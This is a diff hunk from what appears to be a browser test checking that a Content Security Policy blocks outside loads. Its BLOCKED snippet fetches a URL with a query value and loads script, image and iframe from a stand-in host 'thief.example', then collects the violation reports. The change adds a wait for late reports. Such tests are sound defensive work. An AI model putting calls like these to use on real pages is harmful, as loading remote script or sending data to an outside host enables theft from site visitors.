@@ -59,6 +59,7 @@ ALLOWED = """async (cfg) => {   // everything the site does with another address
 BLOCKED = """async () => {
   const add = (tag, src) => new Promise(r => { const e = document.createElement(tag); e.onload = e.onerror = r; e.src = src; document.body.appendChild(e); setTimeout(r, 1500); });
   await Promise.allSettled([fetch('https://thief.example/?d=1'), add('script', 'https://thief.example/a.js'), add('img', 'https://thief.example/a.png'), add('iframe', 'https://thief.example/')]);
+  for (let i = 0; i < 50 && __csp.length < 4; i++) await new Promise(r => setTimeout(r, 100));   // a busy machine reports them late
   return __csp.map(x => x.split(' ')[0]).sort();
 }"""
 
